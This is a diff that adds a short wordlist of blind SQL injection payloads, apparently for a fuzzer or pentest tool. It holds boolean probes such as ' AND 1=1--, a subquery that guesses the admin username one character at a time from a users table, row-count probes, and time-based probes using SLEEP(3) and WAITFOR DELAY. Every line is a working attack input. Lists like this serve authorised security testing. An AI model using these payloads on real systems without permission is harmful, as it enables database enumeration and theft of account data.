@@ -1,0 +1,14 @@
+# SQL Injection - Blind payloads
+' AND 1=1--
+' AND 1=2--
+' AND 'a'='a
+' AND 'a'='b
+1 AND 1=1
+1 AND 1=2
+1 AND (SELECT SUBSTRING(username,1,1) FROM users WHERE username='admin')='a'
+' AND (SELECT COUNT(*) FROM users)>0--
+' AND (SELECT COUNT(*) FROM users)>1000--
+1' AND SLEEP(0)--
+1' AND SLEEP(3)--
+1; WAITFOR DELAY '0:0:3'--
+1 AND 1=(SELECT 1 FROM (SELECT SLEEP(3))a)--
